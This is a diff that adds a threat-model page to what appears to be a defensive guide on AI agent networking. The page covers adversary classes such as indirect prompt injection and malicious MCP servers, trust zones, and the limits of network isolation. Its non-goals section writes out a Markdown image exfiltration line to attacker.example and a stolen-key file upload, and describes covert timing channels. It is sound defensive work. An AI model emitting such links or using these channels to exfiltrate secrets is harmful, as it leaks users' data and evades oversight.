@@ -1,0 +1,59 @@
+---
+title: Threat Model and Trust Boundaries
+description: "Formal adversary classes, trusted computing base boundaries, explicit non-goals of network isolation, and governance crosswalks for AI agent networking."
+---
+
+import { Aside } from '@astrojs/starlight/components';
+
+<div class="layer-meta"><span>Flows 1 to 6</span><span>Security model</span><span>Vendor-neutral</span></div>
+
+Network rules only work when you state clearly who you are defending against, what sits inside the Trusted Computing Base (TCB), and which attacks network isolation cannot stop on its own.
+
+## Five common adversary classes
+
+Production agent deployments face five distinct threat actors. Each actor reaches a different layer of the stack and requires different controls:
+
+| Adversary class | How the attack enters | Primary flows abused | What stops it |
+| --- | --- | --- | --- |
+| Indirect prompt injection | Untrusted webpage, Git issue, document, or MCP tool output steers a benign harness | Flows 2, 3, 4, 5 | Empty `netns`, L7 gateway Flow 3 allowlists, secret-free sandboxes, strict CSP in Flow 5 UIs |
+| Malicious tool, MCP server, or skill | Compromised `npx`/`uvx` package, rug-pulled MCP schema, or `TracerPid`-evasive binary | Flows 2, 4, 5 | OS socket confinement, `seccomp` blocking `AF_VSOCK`/`io_uring`, pinned schema hashes, eBPF tracing |
+| Over-collecting harness vendor | Closed client binary or delayed feature-flag collector (such as Umber Finch) | Flow 6 | Default-deny external PEP, L7 path pinning on Flow 1 hosts, Stage 2 idle captures |
+| Malicious multi-tenant workload | Untrusted user code running inside a shared cluster or sandbox pool | Flows 2, 4, 5 (lateral) | Hardware VM or `gVisor` boundary, IP-less pods (`KEP-6313`), per-tenant netstack quotas |
+| Compromised host node or rogue operator | Root access on the worker node hosting the agent sandbox | Host kernel, local keys | Per-node workload attestation (`NodeRestriction`), off-node PEP/KMS, Confidential Computing (SEV-SNP/TDX) |
+
+Notice the fifth row: standard OS confinement (`netns`, `seccomp`, `gVisor`, `bwrap`) protects the host and the network *from* a compromised agent. Protecting an agent's secrets *from* a compromised host kernel requires moving secrets off the node (to an external gateway or KMS) or running inside hardware-attested Confidential Computing enclaves.
+
+## Trusted Computing Base vs. untrusted execution zones
+
+Treat everything driven by model outputs or third-party tool packages as untrusted:
+
+| Zone | Components | Allowed to hold real secrets? | Network capability |
+| --- | --- | --- | --- |
+| Untrusted execution zone | LLM outputs, agent harness, shell subshells, local `stdio` MCP servers, headless browser renderers | No (phantom tokens or task-scoped attenuated credentials only) | Loopback or isolated `tun`/`AF_UNIX` channel to the local boundary; zero direct internet or LAN routes |
+| Tier 1 node confinement boundary | Host kernel or microVM VMM, `bwrap`/`seccomp`/Landlock, userspace netstack (`kube-netstack`), Cilium/Tetragon/eBPF hooks | No upstream API keys; holds only node-attested mTLS identity to reach Tier 2 | Mediates raw frames and sockets, drops literal IPs, stamps verified workload identity |
+| Tier 2 external policy and identity boundary | Egress PEP, LLM/MCP gateway, SPIRE/IdP, KMS, external SIEM | Yes (upstream MaaS keys, STS/WIF federation, signing keys) | Policy-before-DNS, dial-time anti-SSRF, L7 allowlists, credential injection, immutable audit logs |
+
+## What network isolation cannot solve (explicit non-goals)
+
+Even a textbook empty `netns` plus an external L7 PEP leaves four attack classes open. Acknowledge them explicitly in every security review so teams pair network controls with data and application defenses:
+
+1. Semantic exfiltration over legitimately allowed channels: if a coding agent is allowed to open GitHub pull requests, post Slack messages, or write to an internal Jira ticket, a prompt injection can hide secrets inside an allowed `POST` body or PR comment. Network rules cannot decide whether a code diff contains leaked credentials; you need secret scanning, DLP, and repository/org path allowlists.
+2. Markdown image rendering exfiltration in Flow 5 UIs: even with zero tools and zero Flow 3 access, an LLM can output `![img](https://attacker.example/i?d=<encoded-secret>)`. When a web UI, IDE, or chat client renders that Markdown, the *viewer's* browser fetches the URL automatically. Defend Flow 5 UIs with strict Content Security Policy (`img-src 'self'`) or image proxying that strips untrusted origins.
+3. Bring-your-own-key (BYO-key) exfiltration on allowlisted MaaS domains: allowing `api.openai.com` or `api.anthropic.com` by hostname without a gateway stripping client-supplied credentials lets a compromised tool upload local files to an attacker's account using `Authorization: Bearer sk-attacker-key` against `/v1/files`. Route Flow 1 through a virtual-origin gateway that pins exact paths and overwrites auth headers.
+4. Storage- and queue-mediated lateral movement and timing covert channels: two isolated agents that cannot open a TCP socket to each other can still attack each other through a shared Git branch, S3 bucket, Redis queue, or vector database (poisoning RAG context). Likewise, an attacker who controls Flow 1 prompt content can modulate request timing or payload lengths as a low-bandwidth covert channel.
+
+<Aside type="note" title="Defense in depth rule">
+  Treat network confinement as a hard blast-radius boundary, not a standalone silver bullet. Pair it with minimal filesystem mounts, secretless sandboxes, strict Flow 3 allowlists, and human approval for high-impact mutations.
+</Aside>
+
+## Governance crosswalk (NIST, OWASP, and MITRE ATLAS)
+
+Security and compliance teams can map the Six Flows and controls in this guide directly to standard governance frameworks:
+
+| Framework control | Agentic networking surface | Where verified in this guide |
+| --- | --- | --- |
+| NIST SP 800-207 (Zero Trust Architecture) | Replace implicit host-network trust (`HTTP_PROXY`, shared Pod CIDR) with per-workload mTLS/SPIFFE and external PEPs | [Sockets and OS isolation](/agents.net/stack/sockets-and-isolation/), [Topologies and operations](/agents.net/architecture/topologies-and-operations/) |
+| OWASP Top 10 for LLM / Agentic Apps (Prompt Injection, Excessive Agency, Supply Chain) | Flow 2/3 egress confinement, Flow 3 allowlist gating, MCP schema pinning, offline Biscuit attenuation | [LLM gateways](/agents.net/stack/llm-gateways/), [Agent protocols](/agents.net/stack/agent-protocols/), [Identity and credentials](/agents.net/stack/identity-and-credentials/) |
+| MITRE ATLAS (Exfiltration via AI Services, Prompt Injection, Tool Poisoning) | Stopping provider-side `web_fetch` exfil, DNS label tunneling, IMDS SSRF, and MCP rug-pull callbacks | [DNS, TLS, and proxies](/agents.net/stack/dns-tls-and-proxies/), [DGT and ARTEX](/agents.net/case-studies/dgt-artex/), [Security checklist](/agents.net/reference/security-checklist/) |
+
+Next: inspect the kernel primitives that build Tier 1 confinement in [Sockets and OS isolation](/agents.net/stack/sockets-and-isolation/).
